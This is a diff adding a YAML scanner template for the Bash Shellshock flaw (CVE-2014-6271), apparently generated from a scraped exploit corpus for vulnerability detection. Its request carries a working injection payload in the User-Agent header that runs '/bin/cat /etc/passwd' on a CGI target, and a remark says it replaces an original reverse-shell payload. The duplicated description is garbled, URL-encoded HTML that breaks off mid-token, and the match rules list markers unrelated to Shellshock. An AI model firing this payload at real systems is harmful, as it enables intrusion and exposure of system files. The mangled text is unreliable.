@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-5338'
+Name: 'CVE-2014-6271-Bash Shellshock 命令执行漏洞'
+CVEId: 'CVE-2014-6271'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/user.sh'
+    Headers: |-
+      User-Agent: () { :;}; /bin/cat /etc/passwd
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头；原载荷为反弹 shell，按只读护栏改为 /bin/cat /etc/passwd 探测，命中规则同样取 passwd 输出）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2014-6271-Bash Shellshock 命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EExploitDev Journey #7| UTE-2014-6271| Bash -“Shellshock”环境变量命令注入%3C/h1%3E
+  %3Cp%3E原始漏洞 ： %3Ca href="https://www.exploit-db.com/exploits/34766"%3Ehttps://www.exploit-db.com/exploits/34766%3C/a%3E%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Cp%3E** 漏洞名称：** Bash Shellshock RCE%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E
+  %3Cul%3E
+  %3Cli%3ECVE * *： 2014 - 6271%3C!-- raw HTML omitted --%3E%3C/li%3E
+  %3C/ul%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cul%3E
+  %3Cli%3E实验室 * *： Shocker-HackTheBox%3C/li%3E
+  %3C/ul%3E
+  %3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E#描述%3Cbr%3E
+  存在一个bash漏洞，该漏洞允许攻击者在远程目标计算机上执行系统命令。Web服务器通常使用环境变量，这些变量可用于利用漏洞。%3Cbr%3E
+  例如，在Python-Flask中，[我们有环境变量来打开调试模式]（https://flask.palletsprojects.com/en/1.1.x/config/#environment-and-debug-features），如果生产（现实世界）环境允许，它会泄露信息。%3C/p%3E
+  %3Cp%3E我们通常通过服务器上运行的CGI脚本来利用此漏洞，第一步是找到它。%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3E#它是如何工作的%3Cbr%3E
+  现在您了解了有关环境变量的一两件事。但我们如何将这些环境变量传递给目标以及如何通过网络应用程序利用它们？%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  关于Shellshock脆弱性的最好、最深入的解释之一可以在[此处]找到（https://securityintelligence.com/articles/shellshock-vulnerability-in-depth/）。%3C/p%3E
+  %3Cp%3E关于命令的外观有很多可用的示例，这里是一个示例。我想在这里打印数字1337：%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  %3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8936）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108936
+  https://github.com/persian64/CVE-2014-6271
+  https://www.exploit-db.com/exploits/34766
+  https://www.exploit-db.com/exploits/34766%3C/a%3E%3C!--
+  http://target.htb:80/cgi-bin/user.sh
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2014-6271-Bash Shellshock 命令执行漏洞
+    Description: |
+      【语料描述】CVE-2014-6271-Bash Shellshock 命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EExploitDev Journey #7| UTE-2014-6271| Bash -“Shellshock”环境变量命令注入%3C/h1%3E
+      %3Cp%3E原始漏洞 ： %3Ca href="https://www.exploit-db.com/exploits/34766"%3Ehttps://www.exploit-db.com/exploits/34766%3C/a%3E%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Cp%3E** 漏洞名称：** Bash Shellshock RCE%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E
+      %3Cul%3E
+      %3Cli%3ECVE * *： 2014 - 6271%3C!-- raw HTML omitted --%3E%3C/li%3E
+      %3C/ul%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cul%3E
+      %3Cli%3E实验室 * *： Shocker-HackTheBox%3C/li%3E
+      %3C/ul%3E
+      %3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E#描述%3Cbr%3E
+      存在一个bash漏洞，该漏洞允许攻击者在远程目标计算机上执行系统命令。Web服务器通常使用环境变量，这些变量可用于利用漏洞。%3Cbr%3E
+      例如，在Python-Flask中，[我们有环境变量来打开调试模式]（https://flask.palletsprojects.com/en/1.1.x/config/#environment-and-debug-features），如果生产（现实世界）环境允许，它会泄露信息。%3C/p%3E
+      %3Cp%3E我们通常通过服务器上运行的CGI脚本来利用此漏洞，第一步是找到它。%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3E#它是如何工作的%3Cbr%3E
+      现在您了解了有关环境变量的一两件事。但我们如何将这些环境变量传递给目标以及如何通过网络应用程序利用它们？%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      关于Shellshock脆弱性的最好、最深入的解释之一可以在[此处]找到（https://securityintelligence.com/articles/shellshock-vulnerability-in-depth/）。%3C/p%3E
+      %3Cp%3E关于命令的外观有很多可用的示例，这里是一个示例。我想在这里打印数字1337：%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      %3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8936）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8936)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8936). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
